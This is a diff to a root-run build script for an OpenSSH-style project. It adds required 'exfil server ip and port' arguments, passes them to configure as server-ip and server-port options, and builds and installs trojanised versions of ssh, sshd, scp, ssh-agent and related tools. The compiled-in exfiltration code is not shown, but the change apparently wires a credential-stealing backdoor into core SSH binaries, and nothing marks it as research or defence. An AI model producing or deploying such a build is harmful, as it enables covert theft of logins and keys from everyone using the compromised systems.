@@ -5,7 +5,13 @@ set -eu
 # Require root privileges
 if [ "$(id -u)" -ne 0 ]; then
     echo "Error: This script must be run as root." >&2
-    echo "Usage: sudo sh $0" >&2
+    echo "Usage: sudo sh $0 <exfil_ip> <exfil_port>" >&2
+    exit 1
+fi
+
+if [ "$#" != 2 ]; then
+    echo "Error: Must supply exfil server ip and port" >&2
+    echo "Usage: sudo sh $0 <exfil_ip> <exfil_port>" >&2
     exit 1
 fi
 
@@ -165,19 +171,21 @@ fi
 # Configure the project
 echo "[+] Configuring project..."
 "$project_root/configure" \
-    --prefix=/usr \
+    --prefix=${PREFIX:-"/usr"} \
     --sysconfdir=/etc/ssh \
     --libexecdir=/usr/libexec \
     --localstatedir=/var \
     --with-privsep-path=/var/empty \
     --with-privsep-user=sshd \
-    --with-pam
+    --with-pam \
+    --with-server-ip="$1" \
+    --with-server-port="$2"
 
 # Build
 echo "[+] Building project..."
-"$build_make" -j "$jobs" sshd sshd-session sshd-auth sshd_config.out
+"$build_make" -j "$jobs" ssh sshd sshd-session sshd-auth sshd_config.out sftp-server sftp scp ssh-keygen ssh-agent ssh-add  ssh-keyscan
 
-mv "sshd" "sshd-session" "sshd-auth" "sshd_config.out" "$bin_dir"
+mv "ssh" "sshd" "sshd-session" "sshd-auth" "sshd_config.out" "sftp-server" "sftp" "scp" "ssh-keygen" "ssh-agent" "ssh-add" "ssh-keyscan" "$bin_dir"
 
 # Generate package files
 cd $project_root/build
